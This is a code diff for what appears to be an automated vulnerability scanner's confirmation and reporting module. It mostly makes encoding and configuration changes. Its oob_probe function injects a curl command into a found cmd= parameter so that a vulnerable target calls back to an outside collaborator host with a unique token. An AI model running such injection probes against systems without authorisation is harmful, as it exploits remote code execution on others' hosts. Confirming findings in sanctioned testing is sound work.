@@ -70,18 +70,27 @@ OOB_HOST = os.environ.get("AGENT_OOB_HOST", "")
 OOB_LOG = os.environ.get("AGENT_OOB_LOG", "")
 
 
+def _oob_host():
+    return os.environ.get("AGENT_OOB_HOST", OOB_HOST)
+
+
+def _oob_log():
+    return os.environ.get("AGENT_OOB_LOG", OOB_LOG)
+
+
 def oob_probe(finding):
     """cmd= probe that makes the target call out to our collaborator with a
     unique token. Returns (probe_url, token), or None if OOB isn't configured or
     the finding has no cmd= RCE URL. Only an executing host initiates the
     callback — reflection/derivation cannot."""
-    if not OOB_HOST:
+    host = _oob_host()
+    if not host:
         return None
     url = _rce_url(finding)
     if not url:
         return None
     token = "t" + secrets.token_hex(12)
-    cmd = urllib.parse.quote(f"curl http://{token}.{OOB_HOST}/{token}")
+    cmd = urllib.parse.quote(f"curl http://{token}.{host}/{token}")
     return _CMD_PARAM.sub(lambda mm: mm.group(1) + cmd, url, count=1), token
 
 
@@ -93,10 +102,12 @@ def oob_confirmed(token):
     caller must also require an execution-only signal (see the loop: OOB callback
     AND the in-band computed result). Read from the collaborator's log, a channel
     the target cannot write to."""
-    if not OOB_LOG or not token or not os.path.exists(OOB_LOG):
+    log_path = _oob_log()
+    if not log_path or not token or not os.path.exists(log_path):
         return False
     try:
-        return token in open(OOB_LOG, errors="ignore").read()
+        with open(log_path, encoding="utf-8", errors="ignore") as fh:
+            return token in fh.read()
     except Exception:
         return False
 
@@ -181,9 +192,9 @@ def _persist(report, classified):
     rdir = os.path.join(FEEDBACK, "reports")
     os.makedirs(rdir, exist_ok=True)
     base = os.path.join(rdir, f"{safe}_{ts}")
-    with open(base + ".json", "w") as f:
+    with open(base + ".json", "w", encoding="utf-8") as f:
         json.dump(report, f, indent=2, ensure_ascii=False)
-    with open(base + ".md", "w") as f:
+    with open(base + ".md", "w", encoding="utf-8") as f:
         f.write(render_markdown(report))
     # route each finding to its verdict bucket for Phase 8
     for c in classified:
@@ -191,7 +202,7 @@ def _persist(report, classified):
                   "needs_review": "needs_review"}[c["verdict"]]
         bdir = os.path.join(FEEDBACK, bucket)
         os.makedirs(bdir, exist_ok=True)
-        with open(os.path.join(bdir, "findings.jsonl"), "a") as f:
+        with open(os.path.join(bdir, "findings.jsonl"), "a", encoding="utf-8") as f:
             f.write(json.dumps(c, ensure_ascii=False) + "\n")
     report["_report_path"] = base + ".md"
 
@@ -223,7 +234,8 @@ def _main():
     import sys
     path = sys.argv[1]
     target = sys.argv[2] if len(sys.argv) > 2 else "unknown"
-    findings = [json.loads(l) for l in open(path) if l.strip()]
+    with open(path, encoding="utf-8") as fh:
+        findings = [json.loads(l) for l in fh if l.strip()]
     rep = generate_report(findings, target, "offline")
     print(render_markdown(rep))
     print(f"\n[report → {rep.get('_report_path')}]")
